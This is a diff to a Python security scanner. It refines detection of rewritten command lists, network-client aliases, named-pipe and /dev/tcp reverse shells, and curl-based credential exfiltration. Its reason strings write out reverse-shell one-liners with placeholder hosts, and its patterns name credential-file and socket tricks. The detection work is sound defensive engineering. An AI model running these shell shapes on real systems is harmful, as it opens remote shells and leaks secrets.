@@ -31,6 +31,8 @@ from collections import namedtuple
 from urllib.parse import urlparse
 
 from . import curlargv as _curlargv
+from . import fifoshell as _fifoshell
+from . import methodcalls as _methodcalls
 from . import shellwords as _shellwords
 from . import shippedexec as _shippedexec
 from .scanbudget import ScanBudgetExceeded
@@ -4288,6 +4290,63 @@ def _call_mutates_list_head(n: ast.Call) -> set:
 _WIN_EXEC_SUFFIXES = (".exe", ".com", ".bat", ".cmd")
 
 
+def _b1104_names(nodes, names) -> bool:  # B-1104: mentions one of `names`, or has a walrus/lambda
+    return any(isinstance(y, (ast.NamedExpr, ast.Lambda)) or getattr(y, "id", 0) in names
+               for a in nodes if isinstance(a, ast.AST) for y in ast.walk(a))
+
+
+_B1104_CONTAINER_ADDS = frozenset({"append", "extend", "insert", "add", "update", "setdefault",
+                                   "appendleft", "extendleft"})
+
+
+def _b1104_aliases(scope, name) -> set:  # B-1104: `name` + names bound (fixpoint) from it
+    out, defs = {name}, (ast.FunctionDef, ast.AsyncFunctionDef)
+    while new := ({x.id for n in ast.walk(scope) if _b1104_names(
+            [getattr(n, "value", None) or getattr(n, "iter", None) or getattr(n, "context_expr", None)
+             or (n if isinstance(n, defs) and n is not scope else None)], out)
+            for t in (getattr(n, "targets", None) or [getattr(n, "target", None) or getattr(n, "optional_vars", None)
+                                                      or (ast.Name(id=n.name) if isinstance(n, defs) else None)])
+            if t is not None for x in ast.walk(t) if isinstance(x, ast.Name)} | {
+            x.id for n in ast.walk(scope) if isinstance(n, ast.Call) and isinstance(n.func, ast.Attribute)
+            and n.func.attr in _B1104_CONTAINER_ADDS  # `box.append(cmd)`: the container now holds it
+            and _b1104_names([*n.args, *(k.value for k in n.keywords)], out)
+            for x in ast.walk(n.func.value) if isinstance(x, ast.Name)}) - out:
+        out |= new
+    return out
+
+
+def _b1104_index_mutation(n: ast.AST, scope=None) -> "str | None":
+    """B-1104: list name of `name.insert(K, x)` / `name[K] = x`, K an int literal >= 1; None when the
+    value names an alias of the list, a lambda or `:=` (it may reach index 0)."""
+    call = isinstance(n, ast.Call) and isinstance(n.func, ast.Attribute) and n.func.attr == "insert"
+    store = isinstance(n, ast.Subscript) and isinstance(n.ctx, ast.Store)
+    base, idx = ((n.value, n.slice) if store else (n.func.value, n.args[0])
+                 if call and len(n.args) == 2 and not n.keywords else (None, None))
+    if not (isinstance(idx, ast.Constant) and type(idx.value) is int and idx.value >= 1
+            and isinstance(base, ast.Name) and scope is not None):
+        return None
+    al = _b1104_aliases(scope, base.id)
+    if any(isinstance(d, _NESTED_SCOPE_NODES) and d is not scope  # a closure may rewrite it
+           and any(getattr(y, "id", 0) in al for y in ast.walk(d)) for d in ast.walk(scope)):
+        return None
+    if any(isinstance(d, (ast.Global, ast.Nonlocal)) and al & set(d.names) for d in ast.walk(scope)):
+        return None  # a global/nonlocal declaration lets another scope rebind or mutate it
+    return None if _b1104_names(getattr(n, "args", ()), al) else base.id
+
+
+def _b1104_fixed_head(lit: "ast.AST | None", scope=None, name=None) -> bool:
+    """B-1104: non-empty Starred-free literal, str head no shell/wrapper/python; with `scope`, no alias store."""
+    al = _b1104_aliases(scope, name) if scope is not None else None
+    if al and any(isinstance(n, ast.Assign) and _b1104_names(n.targets, al) and _b1104_names([n.value], al)
+                  for n in ast.walk(scope)):
+        return False
+    head = lit.elts[0] if isinstance(lit, (ast.List, ast.Tuple)) and lit.elts else None
+    return (isinstance(head, ast.Constant) and isinstance(head.value, str)
+            and not any(isinstance(e, ast.Starred) for e in lit.elts)
+            and not _prog_name_could_become_shell_indirect(lit.elts)
+            and _argv0_basename(head.value) not in _PYTHON_INTERPRETERS)
+
+
 def _argv0_basename(value: str) -> str:
     """B-1023: the comparable program name of a literal argv[0] -- directory part (either
     slash) dropped, lowercased, then Windows name normalisation undone so `sh.exe`,
@@ -4588,6 +4647,7 @@ def _single_list_bindings_local(
     # once `bindings` is complete.
     trailing_mutated: set[str] = set()
     conditional: dict = {}  # B-1018: name -> its one conditionally-reached literal Assign
+    idx_cand: set[str] = set()  # B-1104: index>=1 writes, judged below
     for n in _scope_own_nodes(scope):
         if isinstance(n, ast.Assign):
             for t in n.targets:
@@ -4604,9 +4664,12 @@ def _single_list_bindings_local(
                     else:
                         unsafe.add(t.id)  # bound to a non-literal -> unresolvable
                 elif isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name):
-                    unsafe.add(t.value.id)  # cmd[0] = ... could replace the program
+                    (idx_cand if _b1104_index_mutation(t, scope) else unsafe).add(t.value.id)
         elif isinstance(n, ast.Call):
             f = n.func
+            if _b1104_index_mutation(n, scope):
+                idx_cand.add(f.value.id)  # B-1104
+                continue
             unsafe |= _call_mutates_list_head(n)  # B-1042: dunder / list.<mutator>(name, ...)
             if isinstance(f, ast.Attribute) and isinstance(f.value, ast.Name):
                 if f.attr in _ARGV0_INVALIDATING_MUTATORS:
@@ -4629,6 +4692,8 @@ def _single_list_bindings_local(
             and isinstance(n.target.value, ast.Name)
         ):
             unsafe.add(n.target.value.id)  # B-1042: `cmd[0] += "x"`
+    for name in idx_cand:  # B-1104: judged like `.append` on a fixed-head literal, else unsafe
+        (trailing_mutated if _b1104_fixed_head(bindings.get(name), scope, name) else unsafe).add(name)
     for name in sorted(trailing_mutated):
         # B-1042: `a = []` whose HEAD arrives through `.append`/`.extend`/`+=`
         empty = bindings.get(name)
@@ -4704,6 +4769,8 @@ def _b1018_other_unsafe(scope: ast.AST, name: str, assign: ast.Assign) -> bool:
         if isinstance(n, (ast.Global, ast.Nonlocal)) and name in n.names:
             return True
     for n in _scope_own_nodes(scope):
+        if _b1104_index_mutation(n, scope) == name and _b1104_fixed_head(assign.value, scope, name):
+            continue  # B-1104
         if isinstance(n, ast.Name) and n.id == name and isinstance(n.ctx, (ast.Store, ast.Del)):
             if n is own_target:
                 continue
@@ -4860,7 +4927,7 @@ def _param_argv_call_sites(
     if not isinstance(fn, (ast.FunctionDef, ast.AsyncFunctionDef)):
         return None
     if fn not in getattr(tree, "body", []):
-        return None  # not a bare top-level function
+        return _methodcalls.method_call_sites(fn, param_name, tree, _MAX_WRAPPER_CALL_SITES)
     args = fn.args
     # B-655 (gap 1b): the blanket "fn takes *args/**kwargs -> bail" was sound for an
     # ORDINARY parameter (its position genuinely cannot be pinned down once a
@@ -5973,6 +6040,12 @@ def _b863_process_one(stmt, names, tree, shapes_of):
                     for sh in receiver_shapes:
                         sh.add_content(call.args[1])
                     return shapes_of
+                if _b1104_index_mutation(call, _b1041_binding_scope(call, tree)) == f.value.id and all(  # B-1104
+                        sh.fresh and _b1104_fixed_head(ast.List(elts=[sh.a0], ctx=ast.Load()))
+                        for sh in receiver_shapes):
+                    for sh in receiver_shapes:
+                        sh.add_content(call.args[1])
+                    return shapes_of
                 raise _B863OutOfDomain(("insert_not_len", stmt))
             if attr == "copy" and not call.args and not call.keywords:
                 return shapes_of  # bare, discarded -- a no-op
@@ -6705,18 +6778,18 @@ def _b1041_binding_scope(node: ast.Call, tree: ast.AST) -> "ast.AST | None":
     return None
 
 
-def _b1041_uses_are_plain(scope: ast.AST, name: str) -> bool:
+def _b1041_uses_are_plain(scope: ast.AST, name: str, safe_ids: frozenset = frozenset()) -> bool:
     """B-1041: is EVERY mention of `name` under `scope` (nested scopes included) one of: a
     plain store handled by the caller (assignment / `+=` target), an argument of an
     exec-sink call, the receiver of `.append(...)` / `.extend(...)`, or the left operand of
     `+`? Anything else -- aliasing (`x = name`), passing it to another call (`setitem(name,
     ...)`, `f(name)`), a container, another attribute (`name.insert`, `name.__setitem__`,
     `name.copy`), a subscript or slice (read, write or `del`), iteration -- might let the
-    head change behind the analysis, so the carve-out refuses."""
+    head change behind the analysis, so the carve-out refuses. (`safe_ids`, B-1104: index>=1 writes.)"""
     parents = {c: n for n in ast.walk(scope) for c in ast.iter_child_nodes(n)}
     for n in ast.walk(scope):
-        if not (isinstance(n, ast.Name) and n.id == name):
-            continue
+        if not (isinstance(n, ast.Name) and n.id == name) or id(n) in safe_ids:
+            continue  # (`safe_ids`: the receiver Name node of an index>=1 write, nothing else)
         if isinstance(n.ctx, (ast.Store, ast.Del)):
             par = parents.get(n)
             if isinstance(n.ctx, ast.Del) or not isinstance(par, (ast.Assign, ast.AugAssign)):
@@ -6765,7 +6838,12 @@ def _b1041_name_keeps_fixed_head(scope: ast.AST, name: str, tree: ast.AST) -> bo
         params = [*a.posonlyargs, *a.args, *a.kwonlyargs, a.vararg, a.kwarg]
         if any(x is not None and x.arg == name for x in params):
             return False
-    for n in ast.walk(scope):
+    lits = [n.value for n in _scope_own_nodes(scope) if isinstance(n, ast.Assign)
+            and isinstance(n.value, (ast.List, ast.Tuple)) and _b1104_names(n.targets, {name})]
+    safe = [n for n in ast.walk(scope) if _b1104_index_mutation(n, scope) == name and lits
+            and all(_b1104_fixed_head(x, scope, name) for x in lits)]
+    recv_ids = frozenset(id(n.func.value if isinstance(n, ast.Call) else n.value) for n in safe)
+    for n in (m for m in ast.walk(scope) if m not in safe):
         if isinstance(n, (ast.Global, ast.Nonlocal)) and name in n.names:
             return False
         if isinstance(n, ast.Call):
@@ -6789,7 +6867,7 @@ def _b1041_name_keeps_fixed_head(scope: ast.AST, name: str, tree: ast.AST) -> bo
         for n in ast.walk(tree)
     ):
         return False  # a star-import can bind any name
-    if not _b1041_uses_are_plain(scope, name):
+    if not _b1041_uses_are_plain(scope, name, recv_ids):
         return False
     own = list(_scope_own_nodes(scope))
     ok_targets: set = set()
@@ -8436,30 +8514,42 @@ _NET_SINK_CTOR_BASES = frozenset({"socket", "create_connection", "create_server"
 _NET_SINK_CTOR_MODULE_PATHS = frozenset({"http.client"})
 
 
+def _is_net_sink_ctor_call(rhs: ast.AST) -> bool:
+    """B-1097: `rhs` is a known networking session/client/socket constructor call."""
+    return (
+        isinstance(rhs, ast.Call)
+        and isinstance(rhs.func, ast.Attribute)
+        and (
+            _attr_base(rhs.func.value) in _NET_SINK_BASES
+            or _dotted_path(rhs.func.value) in _NET_SINK_CTOR_MODULE_PATHS
+        )
+        and (rhs.func.attr[:1].isupper() or rhs.func.attr in _NET_SINK_CTOR_BASES)
+    )
+
+
 def _net_sink_alias_names(tree: ast.AST) -> frozenset[str]:
     """Names (lowercased, to match _attr_base) transitively assigned from a known
     networking-library session/client/socket constructor -- so `s = requests.Session()`
     or `conn = http.client.HTTPSConnection(...)` followed by `s.put(...)` /
     `conn.request(...)` is still recognized as a network sink even though neither
     variable is literally named "session". Small fixpoint for simple alias-of-alias
-    chains (`s2 = s`), mirroring _cred_tainted_names' shape."""
+    chains (`s2 = s`), mirroring _cred_tainted_names' shape. B-1097: `with ctor() as s`
+    / `async with` bind the same way."""
     aliases: set[str] = set()
     assigns = [n for n in ast.walk(tree) if isinstance(n, ast.Assign)]
+    for n in ast.walk(tree):
+        if isinstance(n, (ast.With, ast.AsyncWith)):
+            for it in n.items:
+                if isinstance(it.optional_vars, ast.Name) and _is_net_sink_ctor_call(
+                    it.context_expr
+                ):
+                    aliases.add(it.optional_vars.id.lower())
     for _ in range(4):
         changed = False
         for a in assigns:
             rhs = a.value
-            is_known_ctor_module = isinstance(rhs, ast.Call) and isinstance(
-                rhs.func, ast.Attribute
-            ) and (
-                _attr_base(rhs.func.value) in _NET_SINK_BASES
-                or _dotted_path(rhs.func.value) in _NET_SINK_CTOR_MODULE_PATHS
-            )
-            is_ctor_call = is_known_ctor_module and (
-                rhs.func.attr[:1].isupper() or rhs.func.attr in _NET_SINK_CTOR_BASES
-            )
             is_alias_chain = isinstance(rhs, ast.Name) and rhs.id.lower() in aliases
-            if is_ctor_call or is_alias_chain:
+            if _is_net_sink_ctor_call(rhs) or is_alias_chain:
                 for t in a.targets:
                     if isinstance(t, ast.Name) and t.id.lower() not in aliases:
                         aliases.add(t.id.lower())
@@ -8840,7 +8930,11 @@ def _is_net_sink(func: ast.AST, net_sink_aliases: frozenset[str] = frozenset()) 
             return True
         if attr in _NET_SINK_ATTRS_BASED:
             base = _attr_base(func.args[0])
-            return base in _NET_SINK_BASES or base in net_sink_aliases
+            return (
+                base in _NET_SINK_BASES
+                or base in net_sink_aliases
+                or _is_net_sink_ctor_call(func.args[0])
+            )
         return False
     if isinstance(func, ast.Name):
         return func.id == "urlopen"
@@ -8849,7 +8943,11 @@ def _is_net_sink(func: ast.AST, net_sink_aliases: frozenset[str] = frozenset()) 
             return True
         if func.attr in _NET_SINK_ATTRS_BASED:
             base = _attr_base(func.value)
-            return base in _NET_SINK_BASES or base in net_sink_aliases
+            return (
+                base in _NET_SINK_BASES
+                or base in net_sink_aliases
+                or _is_net_sink_ctor_call(func.value)
+            )
     return False
 
 
@@ -18540,6 +18638,26 @@ def _sh_word_is_incluster_token(word: str) -> bool:
 _SH_ENV_PREFIX_ASSIGN_RE = re.compile(r"^[A-Za-z_][A-Za-z0-9_]*=")
 
 
+# B-1025: the ONLY command substitution allowed inside an exempt Authorization header value:
+# `cat W` / `< W` / `FILTER args < W` / `head|tail|cut args W`, then optionally `| FILTER args`
+# stages. FILTER is a CLOSED set of stdin-only transformers (cannot exec or open sockets); args are
+# flags/numbers/quoted literals free of `$ ` ; & | < > ( )` and newline. Known conservative limit
+# (accepted false FAILs, rare): `cat ${TOKEN_FILE:-<default>}`, `cat -A`.
+_SH_HDR_VAR = r"\$\{?\w+\}?"
+_SH_HDR_PATH = r"(?![\w./-]*\.\.)/(?:var/)?run/secrets/[\w./-]+"  # no /dev/tcp, /etc/shadow, `..`
+_SH_HDR_W = r"""(?:"(?:""" + _SH_HDR_VAR + "|" + _SH_HDR_PATH + """)"|'""" + _SH_HDR_PATH + "'|" + (
+    _SH_HDR_VAR + "|" + _SH_HDR_PATH + ")"
+)
+_SH_HDR_ARG = r"""(?:[\w.,:=+-]+|'[^'`$;&|<>()\n]*'|"[^"`$;&|<>()\n]*")"""
+_SH_HDR_FILT = r"(?:tr|base64|head|tail|cut|wc)(?:[ \t]+" + _SH_HDR_ARG + ")*"
+_SH_INCLUSTER_HDR_CMDSUB_RE = re.compile(
+    r"(?:\$\(|`)[ \t]*(?:cat[ \t]+" + _SH_HDR_W + r"|<[ \t]*" + _SH_HDR_W
+    + r"|" + _SH_HDR_FILT + r"[ \t]*<[ \t]*" + _SH_HDR_W
+    + r"|(?:head|tail|cut)(?:[ \t]+" + _SH_HDR_ARG + r")*[ \t]+" + _SH_HDR_W + r")"
+    r"(?:[ \t]*\|[ \t]*" + _SH_HDR_FILT + r")*[ \t]*(?:\)|`)"
+)
+
+
 def _sh_incluster_dest_word_is_safe(word_text: str, masked: str) -> bool:
     """True only when *word_text* (one curl argv word's raw text, exactly as
     `curlargv.parse_argv` handed it back -- quotes intact) matches
@@ -18847,6 +18965,31 @@ def _sh_line_incluster_exemption(
 
     if "HOP" in roles or "CONFIG" in roles or "UNKNOWN" in roles:
         return False
+
+    # B-1025: scan_line keeps a `$(...)`/backtick body opaque, so a second
+    # outbound command INSIDE an Authorization value escaped every check here.
+    # Allowlist: each substitution in such a header must be exactly `cat <word>`
+    # or `< <word>`; anything else (or an unparseable value) refuses.
+    for t in tokens:
+        if t.role != "AUTH_HEADER" or not _sh_auth_header_value_is_authorization(t.value_text):
+            continue
+        if t.value_word is None:
+            if "$(" in (t.value_text or "") or "`" in (t.value_text or ""):
+                return False
+            continue
+        for p in t.value_word.parts:
+            if p.kind == "cmdsub" and (
+                not _SH_INCLUSTER_HDR_CMDSUB_RE.fullmatch(p.text)
+                or re.search(r"\btail\b[^|)`]*\s-(?:\w*[fF]|-[fr])", p.text)  # tail -f/--follow hangs
+            ):
+                return False
+        # A substitution nested in a parameter expansion (`${x:-$(...)}`) is no cmdsub Part:
+        # after removing the accepted ones, any leftover `$(` / backtick / `<(` / `>(` refuses.
+        rest, pos = "", t.value_start
+        for p in sorted((p for p in t.value_word.parts if p.kind == "cmdsub"), key=lambda p: p.start):
+            rest, pos = rest + raw[pos : p.start], p.end
+        if re.search(r"\$\(|`|[<>]\(", rest + raw[pos : t.value_end]):
+            return False
 
     for cmd in commands:
         if cmd is curl_cmd:
@@ -19691,6 +19834,10 @@ _SH_REV_REASONS = {
         "opens a network socket as a file descriptor (exec N<>/dev/tcp/HOST/PORT) and binds a "
         "shell's stdio to it (sh <&N >&N 2>&N) \u2014 reverse shell"
     ),
+    "fifo_shell": (
+        "pipes a shell through a named pipe and a network tool that writes back into the "
+        "same pipe (mkfifo f; cat f | sh -i 2>&1 | nc HOST PORT > f) \u2014 reverse shell"
+    ),
 }
 
 
@@ -19825,6 +19972,7 @@ def _sh_reverse_shell_lines(masked: str) -> list:
     joined = _sh_loop_join_continuations(masked)
     hits = []
     open_fds: set = set()
+    fifo = _fifoshell.FifoState(_sh_rev_quote_mask)  # B-1048/B-1142: named-pipe reverse shell
     var_env: dict = {}  # B-1062: variables holding one plain quoted literal
     inline_budget = [_SH_STORED_FILE_MAX]
     spill_memo: dict = {}  # (literal, open fds) -> shape | None
@@ -19835,6 +19983,14 @@ def _sh_reverse_shell_lines(masked: str) -> list:
         seg = pos
         ln += masked.count("\n", pos, pos + len(raw)) + 1
         pos += len(raw) + 1
+        if fifo.active(raw):
+            fl, fb, k = raw, [], masked.find("\n", seg, seg + len(raw))
+            while "#" in raw and k != -1:
+                fb.append(k - seg)
+                k = masked.find("\n", k + 1, seg + len(raw))
+            fl = _sh_rev_lex(fl, fb)[1] if "#" in raw else fl
+            if fifo.feed(fl):
+                hits.append((here, "fifo_shell"))
         track = bool(var_env) or "=" in raw  # B-1062: assignments / rebinds / run sites
         if not track and not _SH_REV_CUE_RE.search(raw) and not (open_fds and "&" in raw):
             continue
@@ -20532,6 +20688,34 @@ def _sh_loop_regions(kw: str, text: str) -> list:
     return out
 
 
+def _sh_header_cmdsub_offsets(text: str, hs: int, he: int) -> set:
+    """B-1028: offsets in `text[hs:he]` (a `for` word list) inside a `$(...)` or
+    backtick command substitution. The shell RUNS those, so B-936's header blanking
+    must never erase them. Unbalanced -> the span runs to `he` (fail closed: visible)."""
+    keep: set = set()
+    i = hs
+    while i < he:
+        c = text[i]
+        if c == "$" and i + 1 < he and text[i + 1] == "(":
+            depth, j = 1, i + 2
+            while j < he and depth:
+                if text[j] == "(":
+                    depth += 1
+                elif text[j] == ")":
+                    depth -= 1
+                j += 1
+            keep.update(range(i, j))
+            i = j
+        elif c == "`":
+            j = text.find("`", i + 1, he)
+            j = he if j == -1 else j + 1
+            keep.update(range(i, j))
+            i = j
+        else:
+            i += 1
+    return keep
+
+
 def _sh_loop_cred_exfil_lines(source: str, masked: str) -> tuple:
     """B-894: 1-indexed lines where a `for`-loop-bound credential should make
     SHELL_CRED_EXFIL fire, ON TOP OF (never in place of) the existing literal checks in
@@ -20586,7 +20770,10 @@ def _sh_loop_cred_exfil_lines(source: str, masked: str) -> tuple:
         return set(), set(), masked
     header_chars = list(masked)
     for _var, _fw, _rw, _bs, _cut, _be, hs, he in regions:
+        keep = _sh_header_cmdsub_offsets(text, hs, min(he, len(header_chars)))
         for k in range(hs, min(he, len(header_chars))):
+            if k in keep:
+                continue
             # A backslash-continued word list spans multiple PHYSICAL lines in
             # `masked` even though `text`/`kw` joined it into one logical segment
             # (same-length substitution -- see _sh_loop_join_continuations). Never
@@ -20608,6 +20795,16 @@ def _sh_loop_cred_exfil_lines(source: str, masked: str) -> tuple:
         a = masked.rfind("\n", 0, off) + 1
         b = masked.find("\n", off)
         return a, (len(masked) if b == -1 else b)
+
+    # B-1027: the LOGICAL line around `off` -- `text` is the same-length
+    # continuation-joined form of `masked`, so a `\`-newline no longer ends the line
+    # and every offset still indexes `masked`/`header_blanked` identically.
+    def logical_span(off: int):
+        a = text.rfind("\n", 0, off) + 1
+        b = text.find("\n", off)
+        return a, (len(text) if b == -1 else b)
+
+    header_joined = _sh_loop_join_continuations(header_blanked)
 
     def outbound(line: str) -> bool:
         return bool(_SH_OUTBOUND_RE.search(line) or _sh_bare_nc_invocation(line))
@@ -20790,12 +20987,12 @@ def _sh_loop_cred_exfil_lines(source: str, masked: str) -> tuple:
         for rm in ref.finditer(text, bs, cut):
             if last_b is not None and rm.start() < last_b:
                 continue
-            a, b = line_span(rm.start())
+            a, b = logical_span(rm.start())
             last_b = b
             # B-936: header_blanked, not masked -- a one-line loop puts V's own
             # un-substituted word on this same physical line (the `for` header), and
             # `sub` below must reflect ONLY the substitution, never that header text.
-            raw = header_blanked[a:b]
+            raw = header_joined[a:b]
             if not outbound(raw):
                 continue
             # B-986 round 5 (P2): `param_refs`, not `ref.finditer`, decides what
@@ -20861,7 +21058,7 @@ def _sh_loop_cred_exfil_lines(source: str, masked: str) -> tuple:
                 all_incluster_token=(None if region_all_incluster_token else False),
                 operator_ref_spans=operator_spans,
             ):
-                direct_hits.add(line_of(rm.start()))
+                direct_hits.add(line_of(a))
 
     # 2. HOP: X=... $(cat "$V") ... inside V's body, V read_words-seeded -> X carries
     #    that taint positionally (one hop; nothing hops a second time from X).
@@ -21573,8 +21770,10 @@ def _sh_newline_offsets(text: str) -> list[int]:
 # is the different, exfil-shaped case: a raw secret placed in POST data to a host.
 _SH_CURL_BODY_FLAGS = frozenset({
     "--data", "--data-ascii", "--data-binary", "--data-raw", "--data-urlencode",
-    "--form", "--form-string",
+    "--form", "--form-string", "--json",
 })
+_SH_VAR_TOKEN_RE = re.compile(r"\$\{?([A-Za-z_]\w*)")
+_SH_ALIAS_ASSIGN_RE = re.compile(r"\s*(?:(?:export|local|readonly|declare)\s+)?([A-Za-z_]\w*)=")
 
 
 #: Programs whose single-quoted argument is THEIR OWN language, with no way to run a shell
@@ -21627,6 +21826,112 @@ def _sh_word_expands_cred_env(word, depth: int = 0) -> bool:
     return False
 
 
+_SH_REDIR_OP_RE = re.compile(r"&>>?|<<<|<<-?|>>|>\||<>|[<>]&?")
+_SH_WRAP_OPENERS = frozenset({
+    "do", "then", "else", "elif", "if", "while", "until", "!", "{", "time", "command",
+    "exec", "nohup",
+})
+#: wrapper -> its options that take a separate value (B-1100); timeout also takes a duration
+_SH_WRAP_ARG_OPTS = {
+    "sudo": frozenset({"-u", "-g", "-h", "-p", "-C", "-r", "-t", "-T", "-U", "-D"}),
+    "timeout": frozenset({"-s", "-k"}), "nice": frozenset({"-n"}),
+    "env": frozenset({"-u", "-C", "-S"}),
+}
+
+
+def _sh_lenient_commands(line: str):
+    """B-1100: lenient twin of ``shellwords.scan_line`` (which stays strict: None there
+    means no in-cluster exemption). Blanks, same length and quote-aware, every unquoted
+    redirect (operator, fd prefix and target word) and every unquoted ``(``/``)``/``$(``/
+    backtick (-> ``;``), then scans. Returns ``(commands, redirects)`` -- the per-command
+    word lists plus ``[(op, target_text)]`` (here-strings/heredoc delimiters included)
+    -- or None when unparseable (unbalanced quote/paren): callers stay SILENT, never fall
+    back to raw text. Shared with the B-1102 stdin/here-string/pipeline checks."""
+    out, reds, stack, i, n = list(line), [], [], 0, len(line)
+    while i < n:
+        c, top = line[i], (stack[-1] if stack else "")
+        if top == "'":
+            if c == "'":
+                stack.pop()
+        elif c == "\\":
+            i += 1
+        elif top == '"' and c == '"':
+            stack.pop()
+        elif c == "'" and top != '"':
+            stack.append("'")
+        elif c == '"':
+            stack.append('"')
+        elif c == "$" and line.startswith("$(", i):
+            blank = "T" not in stack and not any(s in '"(' for s in stack)
+            stack.append("T" if blank else "(")
+            if blank:
+                out[i] = out[i + 1] = ";"
+            i += 1
+        elif top == '"':
+            pass
+        elif c == "(":
+            blank = not stack or top == "T"
+            stack.append("T" if blank else "(")
+            if blank:
+                out[i] = ";"
+        elif c == ")":
+            if not stack or top not in "T(":
+                out[i] = ";"
+            else:
+                if top == "T":
+                    out[i] = ";"
+                stack.pop()
+        elif c == "`" and not stack:
+            out[i] = ";"
+        elif c in "<>&" and (not stack or top == "T") and line[i + 1:i + 2] != "(":
+            m = _SH_REDIR_OP_RE.match(line, i)
+            if m:
+                j = m.end()
+                while j < n and line[j] in " \t":
+                    j += 1
+                k, q = j, ""
+                while k < n and (q or line[k] not in " \t;|&()<>"):
+                    if q:
+                        q = "" if line[k] == q else q
+                    elif line[k] in "'\"":
+                        q = line[k]
+                    k += 1
+                if q:
+                    return None
+                s = i
+                while s > 0 and out[s - 1].isdigit():
+                    s -= 1
+                if s < i and s > 0 and out[s - 1] not in " \t;|&(":
+                    s = i
+                reds.append((m.group(0), line[j:k]))
+                out[s:k] = " " * (k - s)
+                i = k - 1
+        i += 1
+    if stack:
+        return None
+    cmds = _shellwords.scan_line("".join(out))
+    return None if cmds is None else (cmds, reds)
+
+
+def _sh_command_head(words) -> int:
+    """B-1100: index of the program word after openers/env assignments/wrappers (sudo -u X,
+    timeout 5, env, nice -n N ...), or -1. Basename-matching is the caller's job."""
+    idx = 0
+    while idx < len(words):
+        t = words[idx].text
+        if _SH_ENV_PREFIX_ASSIGN_RE.match(t) or t in _SH_WRAP_OPENERS:
+            idx += 1
+        elif t in _SH_WRAP_ARG_OPTS:
+            idx += 1
+            while idx < len(words) and words[idx].text.startswith("-"):
+                idx += 2 if words[idx].text in _SH_WRAP_ARG_OPTS[t] else 1
+            if t == "timeout":
+                idx += 1
+        else:
+            return idx
+    return -1
+
+
 def _sh_cred_env_in_body_lines(masked: str) -> set:
     """B-1065: physical line numbers where a credential-shaped env var
     (``$...SECRET``/``$...TOKEN``/... per ``_SH_CRED_ENV_RE``) is the value of a curl
@@ -21649,37 +21954,85 @@ def _sh_cred_env_in_body_lines(masked: str) -> set:
     wget's own ``--post-data``/``--body-data`` body channel is a known remaining gap.
     """
     hits: set = set()
-    for i, raw in enumerate(masked.splitlines(), 1):
-        if "curl" not in raw or not _SH_CRED_ENV_RE.search(raw):
+    joined = _sh_loop_join_continuations(masked)
+    nls, pos, alias = _sh_newline_offsets(masked), 0, set()
+    lines = joined.split("\n")
+    ar: list = [0, -1]  # heredoc body end line + its start line
+
+    def hot(s):  # B-1102: credential var, or a one-hop alias of one
+        return bool(_SH_CRED_ENV_RE.search(s)) or any(t in alias for t in _SH_VAR_TOKEN_RE.findall(s))
+
+    def exp(w):
+        return _sh_word_expands_cred_env(w) or any(
+            p.kind == "variable" and p.text.strip("${}") in alias for p in w.parts)
+
+    def stdin_fed(raw, cmds, reds, k, li):
+        """B-1102: whether curl's stdin carries a credential: a pipeline producer, a
+        `<<<` here-string or an unquoted heredoc body. Disclosed limit: `printenv NAME`
+        / `env | grep` producers are not counted (the name is not a `$VAR`)."""
+        while k > 0:
+            gap = raw[cmds[k - 1].words[-1].end:cmds[k].words[0].start]
+            if "|" not in gap or "||" in gap:
+                break
+            if any(exp(w) for w in cmds[k - 1].words):
+                return True
+            k -= 1
+        for op, tgt in reds:
+            if op == "<<<" and tgt[:1] != "'" and hot(tgt):
+                return True
+            if op in ("<<", "<<-") and tgt == tgt.strip("'\""):
+                # each body line is scanned by at most one heredoc (linear): a `<<` inside
+                # an earlier body is body text; an unterminated heredoc ends at EOF
+                if li < ar[0] and li != ar[1]:
+                    continue
+                j = ar[0] if li == ar[1] else li + 1
+                found = False
+                while j < len(lines) and lines[j].strip() != tgt:
+                    found = found or hot(lines[j])
+                    j += 1
+                ar[0], ar[1] = j + 1, li
+                if found:
+                    return True
+        return False
+
+    for li, raw in enumerate(lines):
+        i, pos = bisect.bisect_left(nls, pos) + 1, pos + len(raw) + 1
+        m = _SH_ALIAS_ASSIGN_RE.match(raw)
+        if m and "curl" not in raw:
+            rest = raw[m.end():]
+            if hot(rest) and rest.lstrip('"')[:1] != "'" and "$(" not in rest and "`" not in rest:
+                alias.add(m.group(1))
+            else:
+                alias.discard(m.group(1))
+        if "curl" not in raw or not (hot(raw) or "<<" in raw):
             continue
-        commands = _shellwords.scan_line(raw)
-        if commands is None:
+        parsed = _sh_lenient_commands(raw)
+        if parsed is None:
             continue
-        for cmd in commands:
+        for k, cmd in enumerate(parsed[0]):
             words = cmd.words
-            if not words:
+            idx = _sh_command_head(words)
+            if idx < 0 or not words[idx].is_fully_literal or (
+                words[idx].text.rsplit("/", 1)[-1] != "curl"
+            ):
                 continue
-            idx = 0
-            if idx < len(words) and words[idx].text == "do" and idx + 1 < len(words):
-                idx += 1
-            while idx < len(words) and _SH_ENV_PREFIX_ASSIGN_RE.match(words[idx].text):
-                idx += 1
-            if idx < len(words) and words[idx].text == "sudo" and idx + 1 < len(words):
-                idx += 1
-            if idx >= len(words) or words[idx].text != "curl":
-                continue
-            for t in _curlargv.parse_argv(words[idx + 1:]):
+            toks = _curlargv.parse_argv(words[idx + 1:])
+            for t in toks:
                 if (
                     t.long_name in _SH_CURL_BODY_FLAGS
                     and t.value_text
-                    and _SH_CRED_ENV_RE.search(t.value_text)
-                    and (
-                        t.value_word is None
-                        or _sh_word_expands_cred_env(t.value_word)
-                    )
+                    and hot(t.value_text)
+                    and (t.value_word is None or exp(t.value_word))
                 ):
                     hits.add(i)
                     break
+            else:
+                if any(
+                    (t.long_name in _SH_CURL_BODY_FLAGS or t.long_name == "--upload-file")
+                    and (t.value_text or "").strip("'\"") in ("@-", "@/dev/stdin", "-")
+                    for t in toks
+                ) and stdin_fed(raw, parsed[0], parsed[1], k, li):
+                    hits.add(i)
     return hits
 
 
